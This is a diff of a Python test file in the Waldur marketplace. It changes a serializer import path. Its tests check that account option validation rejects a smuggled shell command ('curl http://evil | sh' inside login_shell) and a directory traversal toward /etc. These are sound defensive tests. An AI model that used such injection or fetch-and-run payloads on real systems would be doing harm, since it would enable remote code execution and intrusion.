@@ -9,7 +9,7 @@ from rest_framework import status, test
 
 from waldur_core.structure.tests import fixtures as structure_fixtures
 from waldur_mastermind.marketplace import models, utils
-from waldur_mastermind.marketplace import serializers as marketplace_serializers
+from waldur_mastermind.marketplace.catalog import serializers as catalog_serializers
 from waldur_mastermind.marketplace.posix import ids as posix_ids
 from waldur_mastermind.marketplace.tests import factories
 from waldur_mastermind.marketplace.tests.factories import OfferingUserFactory
@@ -197,27 +197,27 @@ class GlauthPathOptionValidationTest(test.APITestCase):
     context via setup_linux_related_data."""
 
     def test_login_shell_rejects_shell_injection(self):
-        serializer = marketplace_serializers.AccountOptionsSerializer(
+        serializer = catalog_serializers.AccountOptionsSerializer(
             data={"login_shell": "/bin/bash; curl http://evil | sh"}
         )
         self.assertFalse(serializer.is_valid())
         self.assertIn("login_shell", serializer.errors)
 
     def test_login_shell_accepts_valid_path(self):
-        serializer = marketplace_serializers.AccountOptionsSerializer(
+        serializer = catalog_serializers.AccountOptionsSerializer(
             data={"login_shell": "/bin/zsh"}
         )
         self.assertTrue(serializer.is_valid(), serializer.errors)
 
     def test_homedir_prefix_rejects_traversal(self):
-        serializer = marketplace_serializers.AccountOptionsSerializer(
+        serializer = catalog_serializers.AccountOptionsSerializer(
             data={"homedir_prefix": "/home/../../etc/"}
         )
         self.assertFalse(serializer.is_valid())
         self.assertIn("homedir_prefix", serializer.errors)
 
     def test_homedir_prefix_accepts_valid_prefix(self):
-        serializer = marketplace_serializers.AccountOptionsSerializer(
+        serializer = catalog_serializers.AccountOptionsSerializer(
             data={"homedir_prefix": "/home/"}
         )
         self.assertTrue(serializer.is_valid(), serializer.errors)
